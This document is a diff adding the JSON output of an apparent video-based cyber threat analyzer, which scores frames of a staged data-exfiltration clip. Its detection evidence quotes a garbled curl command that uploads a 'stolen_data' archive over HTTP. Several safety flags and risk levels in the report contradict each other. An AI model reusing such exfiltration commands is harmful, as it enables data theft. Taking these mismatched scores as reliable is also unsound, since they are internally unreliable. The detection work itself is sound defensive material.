@@ -1,0 +1,409 @@
+{
+  "report_metadata": {
+    "generated_at": "2026-03-09T16:20:59.357921",
+    "analyzer_version": "4.0.0",
+    "architecture": "multi-modal",
+    "active_modalities": [
+      "OCR",
+      "CLIP",
+      "Behavioral",
+      "Fusion"
+    ],
+    "video_file": "C:\\Users\\David jason\\.gemini\\antigravity\\scratch\\cyber_threat_analyzer_v4\\uploads\\6c80c90c_Video05_DataExfiltration.mp4",
+    "video_duration": "15.0s",
+    "video_resolution": "1280x720",
+    "processing_time": "8.3s",
+    "frames_analyzed": 5
+  },
+  "summary": {
+    "overall_risk_level": "HIGH",
+    "risk_score": 71,
+    "video_summary": "This video contains multiple concerning indicators. The observed patterns suggest possible malicious or unauthorized activity. A thorough review by security personnel is recommended.\n\nAnalyzed 5 frames, found potential indicators in 2.",
+    "unique_threats": 1,
+    "total_occurrences": 1,
+    "detected_applications": [
+      "Reddit"
+    ],
+    "threat_breakdown": {
+      "data_theft": 1
+    },
+    "severity_breakdown": {
+      "high": 1
+    },
+    "safe_frames": 3,
+    "threat_frames": 2
+  },
+  "unique_threats": [
+    {
+      "type": "exfiltration_via_http",
+      "name": "Exfiltration via HTTP",
+      "category": "data_theft",
+      "severity": "high",
+      "description": "HTTP-based data exfiltration",
+      "mitre_technique": "T1041",
+      "occurrences": 1,
+      "first_seen": 8.033333333333333,
+      "last_seen": 10.033333333333333,
+      "timestamp_range": "0:08-0:10"
+    }
+  ],
+  "timeline": [
+    {
+      "timestamp": 0.03333333333333333,
+      "timestamp_formatted": "00:00",
+      "content_type": "social_media (Reddit)",
+      "is_safe": true,
+      "threats": [],
+      "caption": "\ud83d\udd12 Sensitive context at 00:00. User viewing Reddit. Activity appears normal.",
+      "evidence_markers": [],
+      "visual_classification": {
+        "scene_type": "normal_terminal",
+        "threat_level": "safe",
+        "confidence": 0.2882,
+        "description": "Normal terminal/development activity",
+        "top_scores": {
+          "normal_terminal": 0.2218,
+          "dark_web": 0.1886,
+          "hacking_terminal": 0.1121,
+          "hacking_os_desktop": 0.0472,
+          "code_editor": 0.0177
+        }
+      },
+      "behavioral_actions": [
+        {
+          "action_type": "terminal_open",
+          "confidence": 1.0,
+          "source": "ocr+clip",
+          "details": "$ "
+        },
+        {
+          "action_type": "file_download",
+          "confidence": 0.45,
+          "source": "clip",
+          "details": "visual:normal_terminal"
+        }
+      ],
+      "fused_assessment": {
+        "fused_threat_score": 0.1379,
+        "fused_confidence": 0.7441,
+        "risk_level": "safe",
+        "ocr_score": 0.0,
+        "visual_score": 0.0,
+        "behavioral_score": 0.2,
+        "modality_agreement": 0.5,
+        "confirmation_bonus": 0.0,
+        "explanation": "Partial agreement across analysis channels.",
+        "contributing_factors": [
+          "DS evidence: Bel=0.15, Pl=0.15, uncertainty=0.00, conflict=0.06"
+        ]
+      }
+    },
+    {
+      "timestamp": 8.033333333333333,
+      "timestamp_formatted": "00:08",
+      "content_type": "terminal",
+      "is_safe": false,
+      "threats": [
+        {
+          "type": "exfiltration_via_http",
+          "category": "data_theft",
+          "severity": "high",
+          "description": "HTTP-based data exfiltration",
+          "matched_text": "curl -x post _f 'filez@/tmp/stolen_data.tar.gz' https:/ file_upload",
+          "confidence": 0.8999999999999999,
+          "mitre_technique": "T1041"
+        }
+      ],
+      "caption": "\u26a0\ufe0f SUSPICIOUS ACTIVITY at 00:08. Observed indicators may suggest Exfiltration Via Http activity in terminal. Pattern observed: 'curl -x post _f 'filez@/tmp/stolen_data.tar.gz' ht'. Technique reference: T1041. Confidence: 89%. Further investigation recommended.",
+      "evidence_markers": [
+        "Pattern: curl -x post _f 'filez@/tmp/stolen_data.tar.gz' ht",
+        "MITRE: T1041"
+      ],
+      "visual_classification": {
+        "scene_type": "hacking_terminal",
+        "threat_level": "critical",
+        "confidence": 0.4087,
+        "description": "Terminal with hacking/exploitation commands detected",
+        "top_scores": {
+          "hacking_terminal": 0.2559,
+          "normal_terminal": 0.1795,
+          "network_scanner": 0.0673,
+          "dark_web": 0.0492,
+          "hacking_os_desktop": 0.0384
+        }
+      },
+      "behavioral_actions": [
+        {
+          "action_type": "terminal_open",
+          "confidence": 0.95,
+          "source": "ocr+clip",
+          "details": "$ "
+        },
+        {
+          "action_type": "file_download",
+          "confidence": 0.8,
+          "source": "ocr+clip",
+          "details": "curl"
+        }
+      ],
+      "fused_assessment": {
+        "fused_threat_score": 0.5882,
+        "fused_confidence": 0.9317,
+        "risk_level": "medium",
+        "ocr_score": 0.675,
+        "visual_score": 0.3678,
+        "behavioral_score": 0.24,
+        "modality_agreement": 0.2883,
+        "confirmation_bonus": 0.0966,
+        "explanation": "Analysis channels show mixed signals.",
+        "contributing_factors": [
+          "Text analysis detected: exfiltration_via_http",
+          "Visual analysis: hacking_terminal",
+          "Cross-modal confirmation boost: +10%",
+          "DS evidence: Bel=0.36, Pl=0.36, uncertainty=0.01, conflict=0.50"
+        ]
+      }
+    },
+    {
+      "timestamp": 10.033333333333333,
+      "timestamp_formatted": "00:10",
+      "content_type": "terminal",
+      "is_safe": true,
+      "threats": [
+        {
+          "type": "exfiltration_via_http",
+          "category": "data_theft",
+          "severity": "high",
+          "description": "HTTP-based data exfiltration",
+          "matched_text": "curl -x post _f 'filez@/tmp/stolen_data.tar.gz' https:; file_upload",
+          "confidence": 0.8999999999999999,
+          "mitre_technique": "T1041"
+        }
+      ],
+      "caption": "\u26a0\ufe0f SUSPICIOUS ACTIVITY at 00:10. Observed indicators may suggest Exfiltration Via Http activity in terminal. Pattern observed: 'curl -x post _f 'filez@/tmp/stolen_data.tar.gz' ht'. Technique reference: T1041. Confidence: 89%. Further investigation recommended.",
+      "evidence_markers": [
+        "Pattern: curl -x post _f 'filez@/tmp/stolen_data.tar.gz' ht",
+        "MITRE: T1041"
+      ],
+      "visual_classification": {
+        "scene_type": "hacking_terminal",
+        "threat_level": "critical",
+        "confidence": 0.285,
+        "description": "Terminal with hacking/exploitation commands detected",
+        "top_scores": {
+          "hacking_terminal": 0.2213,
+          "normal_terminal": 0.1894,
+          "dark_web": 0.145,
+          "network_scanner": 0.071,
+          "hacking_os_desktop": 0.0353
+        }
+      },
+      "behavioral_actions": [
+        {
+          "action_type": "terminal_open",
+          "confidence": 1.0,
+          "source": "ocr+clip",
+          "details": "$ "
+        },
+        {
+          "action_type": "file_download",
+          "confidence": 0.8,
+          "source": "ocr+clip",
+          "details": "curl"
+        }
+      ],
+      "fused_assessment": {
+        "fused_threat_score": 0.4738,
+        "fused_confidence": 0.9111,
+        "risk_level": "medium",
+        "ocr_score": 0.675,
+        "visual_score": 0.2565,
+        "behavioral_score": 0.24,
+        "modality_agreement": 0.3278,
+        "confirmation_bonus": 0.0,
+        "explanation": "Analysis channels show mixed signals.",
+        "contributing_factors": [
+          "Text analysis detected: exfiltration_via_http",
+          "DS evidence: Bel=0.33, Pl=0.33, uncertainty=0.00, conflict=0.52"
+        ]
+      }
+    },
+    {
+      "timestamp": 12.033333333333333,
+      "timestamp_formatted": "00:12",
+      "content_type": "social_media (Reddit)",
+      "is_safe": true,
+      "threats": [],
+      "caption": "\ud83d\udd12 Sensitive context at 00:12. User viewing Reddit. Activity appears normal.",
+      "evidence_markers": [],
+      "visual_classification": {
+        "scene_type": "normal_terminal",
+        "threat_level": "safe",
+        "confidence": 0.2033,
+        "description": "Normal terminal/development activity",
+        "top_scores": {
+          "normal_terminal": 0.1744,
+          "dark_web": 0.16,
+          "hacking_terminal": 0.1007,
+          "code_editor": 0.0511,
+          "hacking_os_desktop": 0.0439
+        }
+      },
+      "behavioral_actions": [
+        {
+          "action_type": "terminal_open",
+          "confidence": 1.0,
+          "source": "ocr+clip",
+          "details": "$ "
+        },
+        {
+          "action_type": "file_download",
+          "confidence": 0.45,
+          "source": "clip",
+          "details": "visual:normal_terminal"
+        }
+      ],
+      "fused_assessment": {
+        "fused_threat_score": 0.1439,
+        "fused_confidence": 0.7017,
+        "risk_level": "safe",
+        "ocr_score": 0.0,
+        "visual_score": 0.0,
+        "behavioral_score": 0.2,
+        "modality_agreement": 0.5,
+        "confirmation_bonus": 0.0,
+        "explanation": "Partial agreement across analysis channels.",
+        "contributing_factors": [
+          "DS evidence: Bel=0.17, Pl=0.17, uncertainty=0.00, conflict=0.04"
+        ]
+      }
+    },
+    {
+      "timestamp": 14.033333333333333,
+      "timestamp_formatted": "00:14",
+      "content_type": "social_media (Reddit)",
+      "is_safe": false,
+      "threats": [],
+      "caption": "\ud83d\udd12 Sensitive context at 00:14. User viewing Reddit. Activity appears normal.",
+      "evidence_markers": [],
+      "visual_classification": {
+        "scene_type": "normal_terminal",
+        "threat_level": "safe",
+        "confidence": 0.2775,
+        "description": "Normal terminal/development activity",
+        "top_scores": {
+          "normal_terminal": 0.1726,
+          "hacking_terminal": 0.1201,
+          "dark_web": 0.114,
+          "code_editor": 0.0528,
+          "hacking_os_desktop": 0.0495
+        }
+      },
+      "behavioral_actions": [
+        {
+          "action_type": "terminal_open",
+          "confidence": 1.0,
+          "source": "ocr+clip",
+          "details": "$ "
+        },
+        {
+          "action_type": "credentials_visible",
+          "confidence": 0.65,
+          "source": "ocr",
+          "details": "user"
+        },
+        {
+          "action_type": "privilege_escalation",
+          "confidence": 0.85,
+          "source": "ocr",
+          "details": "sudo"
+        },
+        {
+          "action_type": "file_download",
+          "confidence": 0.45,
+          "source": "clip",
+          "details": "visual:normal_terminal"
+        }
+      ],
+      "fused_assessment": {
+        "fused_threat_score": 0.7131,
+        "fused_confidence": 0.7388,
+        "risk_level": "high",
+        "ocr_score": 0.0,
+        "visual_score": 0.0,
+        "behavioral_score": 0.765,
+        "modality_agreement": 0.5,
+        "confirmation_bonus": 0.0,
+        "explanation": "Partial agreement across analysis channels.",
+        "contributing_factors": [
+          "Behavioral patterns: terminal_open, credentials_visible, privilege_escalation",
+          "DS evidence: Bel=0.70, Pl=0.70, uncertainty=0.00, conflict=0.21"
+        ]
+      }
+    }
+  ],
+  "critical_findings": [],
+  "recommendations": [
+    "HIGH: Data exfiltration indicators found. Audit sensitive data access and review outbound traffic."
+  ],
+  "behavioral_analysis": {
+    "total_actions_detected": 12,
+    "unique_action_types": 4,
+    "action_breakdown": {
+      "terminal_open": 5,
+      "file_download": 5,
+      "credentials_visible": 1,
+      "privilege_escalation": 1
+    },
+    "sequences_detected": 2,
+    "sequences": [
+      {
+        "name": "Privilege Escalation Sequence",
+        "severity": "critical",
+        "confidence": 0.72,
+        "time_span": "14.0s",
+        "steps_matched": 2,
+        "mitre": [
+          "T1068",
+          "T1548"
+        ]
+      },
+      {
+        "name": "Data Exfiltration Sequence",
+        "severity": "high",
+        "confidence": 0.6133,
+        "time_span": "6.0s",
+        "steps_matched": 2,
+        "mitre": [
+          "T1041",
+          "T1567",
+          "T1048"
+        ]
+      }
+    ],
+    "behavioral_threat_score": 0.6359815346786499
+  },
+  "multimodal_fusion": {
+    "overall_risk_level": "critical",
+    "overall_risk_score": 0.9226,
+    "fused_confidence": 0.8055,
+    "modality_contributions": {
+      "ocr": 0.27,
+      "visual": 0.1249,
+      "behavioral": 0.329
+    },
+    "modality_agreement": 0.4232,
+    "attack_sequences_detected": 2,
+    "visual_threats_detected": 1,
+    "text_threats_detected": 2,
+    "fusion_summary": "Multi-modal fusion analysis detected CRITICAL risk level (score: 92%) across 5 frames. 3 frames flagged as suspicious. Contributing signals: text patterns (27%), visual analysis (12%), behavioral patterns (33%). Temporal analysis detected 2 attack sequence(s), indicating coordinated malicious activity.",
+    "modality_details": {
+      "ocr_weight": 0.5,
+      "visual_weight": 0.25,
+      "behavioral_weight": 0.25,
+      "fusion_strategy": "attention_fusion",
+      "behavioral_boost": 0.3,
+      "novelty_features": true
+    }
+  }
+}
